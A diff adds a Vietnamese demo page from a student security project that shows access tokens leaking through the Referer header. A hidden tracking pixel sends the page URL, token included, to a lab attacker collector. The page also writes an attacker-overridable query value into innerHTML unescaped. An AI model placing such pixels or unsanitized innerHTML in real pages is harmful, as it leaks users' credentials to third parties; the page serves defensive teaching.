@@ -1,0 +1,97 @@
+<!doctype html>
+<html lang="vi">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Mini Shop — Chia sẻ đơn hàng</title>
+<!--
+  TRANG TRÌNH DIỄN KB3a (docs/token-design.md §8, docs/scenarios.md). KHÔNG phải một phần của SPA.
+  Mô phỏng một trang "tưởng vô hại" mà nạn nhân mở, nhưng URL lại chứa access token (?access_token=)
+  — đúng thứ mà app ở Before CỐ Ý chấp nhận khi TOKEN_IN_URL=on.
+
+  Lỗ hổng: trang tải một ảnh từ MÁY KHÁC (máy tấn công). Khi Referrer-Policy là unsafe-url (Nginx đặt
+  theo cờ TOKEN_IN_URL, xem deploy/nginx/snippets/referrer_on.conf), trình duyệt gửi NGUYÊN URL hiện tại
+  — kèm cả ?access_token= — trong header Referer sang máy tấn công. Máy đó đọc Referer, lấy token, phát lại.
+
+  After (TOKEN_IN_URL=off): Nginx KHÔNG đặt unsafe-url nên trình duyệt dùng mặc định
+  strict-origin-when-cross-origin → sang origin khác chỉ gửi origin, không gửi query → token không lộ.
+  Ngoài ra app After cũng từ chối ?access_token= hẳn.
+
+  Trang này chỉ hiển thị để dạy; nó KHÔNG tự gửi token đi đâu ngoài việc tải ảnh (chính là hành vi rò rỉ).
+-->
+<style>
+  :root { color-scheme: light dark; }
+  body { font-family: system-ui, "Segoe UI", sans-serif; max-width: 680px; margin: 40px auto; padding: 0 16px;
+         line-height: 1.5; color: #1c2430; background: #f6f7f9; }
+  @media (prefers-color-scheme: dark) { body { color: #e6e9ee; background: #12151a; } .card { background: #1b2028 !important; border-color: #2c333d !important; } code { background: #2c333d !important; } }
+  h1 { font-size: 1.4rem; }
+  .card { background: #fff; border: 1px solid #e3e6eb; border-radius: 10px; padding: 16px 18px; margin: 16px 0; }
+  code { background: #eef1f5; padding: 1px 5px; border-radius: 4px; word-break: break-all; font-size: 0.9em; }
+  .muted { color: #667085; }
+  .warn { color: #b42318; }
+  .ok { color: #067647; }
+  table { width: 100%; border-collapse: collapse; }
+  td { padding: 4px 6px; vertical-align: top; border-bottom: 1px solid #e3e6eb; }
+  td:first-child { white-space: nowrap; color: #667085; width: 9rem; }
+</style>
+</head>
+<body>
+  <h1>Đơn hàng được chia sẻ với bạn</h1>
+  <p class="muted">Trang mô phỏng dùng cho đồ án (kịch bản KB3a). Mở trang này giống như nạn nhân bấm vào
+    một liên kết chia sẻ mà trên URL có sẵn access token.</p>
+
+  <div class="card">
+    <table>
+      <tr><td>URL hiện tại</td><td><code id="here"></code></td></tr>
+      <tr><td>Token trên URL</td><td><code id="tok"></code></td></tr>
+      <tr><td>Tải ảnh từ</td><td><code id="col"></code></td></tr>
+      <tr><td>Referer máy kia nhận</td><td><span id="leak"></span></td></tr>
+    </table>
+  </div>
+
+  <div class="card">
+    <b>Chuyện gì đang xảy ra</b>
+    <p id="explain" class="muted"></p>
+  </div>
+
+  <!-- Ảnh tải từ máy tấn công: đây là hành vi gây rò rỉ Referer. Chèn bằng JS để lấy collector từ query. -->
+  <img id="pixel" alt="" width="1" height="1" style="opacity:0">
+
+<script>
+  // Không dùng thư viện: trang phải chạy độc lập, chỉ đọc URL của chính nó.
+  const params = new URLSearchParams(location.search);
+  const token = params.get("access_token");
+  // Máy thu thập (Kali trong lab). HTTPS để tránh bị chặn mixed-content (trang này là HTTPS).
+  // Cho override qua ?collector= để test trên máy dev.
+  const collector = params.get("collector") || "https://192.168.50.10:8443/p.png";
+
+  const short = (s) => (s && s.length > 24 ? s.slice(0, 12) + "…" + s.slice(-6) : s);
+  document.getElementById("here").textContent = location.href;
+  document.getElementById("tok").textContent = token ? short(token) : "(không có)";
+  document.getElementById("col").textContent = collector;
+
+  // Chính sách Referrer của trang này do Nginx đặt theo cờ TOKEN_IN_URL (không đọc được từ JS cho chắc,
+  // nên suy từ việc có unsafe-url hay không bằng cách mô tả). Hiển thị Referer mà máy kia SẼ nhận:
+  const leak = document.getElementById("leak");
+  const explain = document.getElementById("explain");
+  // Trình duyệt quyết định Referer theo policy của trang. Ta không đọc được policy đã áp,
+  // nhưng có thể nêu đúng hai khả năng để người xem đối chiếu với máy thu thập.
+  if (token) {
+    leak.innerHTML = '<span class="warn">Nếu trang mở với Referrer-Policy: unsafe-url → máy kia nhận'
+      + ' nguyên URL kèm token.</span><br><span class="ok">Nếu là mặc định (After) → chỉ nhận origin,'
+      + ' không có token.</span>';
+    explain.innerHTML = 'Trang vừa tải một ảnh 1×1 từ <code>' + collector + '</code>. Trình duyệt tự gửi'
+      + ' header <code>Referer</code> kèm theo. Ở <b>Before</b> (TOKEN_IN_URL=on) Nginx đặt'
+      + ' <code>Referrer-Policy: unsafe-url</code> cho trang này nên Referer chứa cả'
+      + ' <code>?access_token=</code>; máy thu thập đọc được token và phát lại. Ở <b>After</b> token không'
+      + ' nằm trên URL và policy mặc định không gửi query sang origin khác.';
+  } else {
+    leak.textContent = "—";
+    explain.textContent = "URL không có access_token. Thêm ?access_token=<token> để tái hiện kịch bản.";
+  }
+
+  // Kích hoạt rò rỉ: gán src để trình duyệt gửi request (kèm Referer) sang máy thu thập.
+  document.getElementById("pixel").src = collector + (collector.includes("?") ? "&" : "?") + "t=" + Date.now();
+</script>
+</body>
+</html>
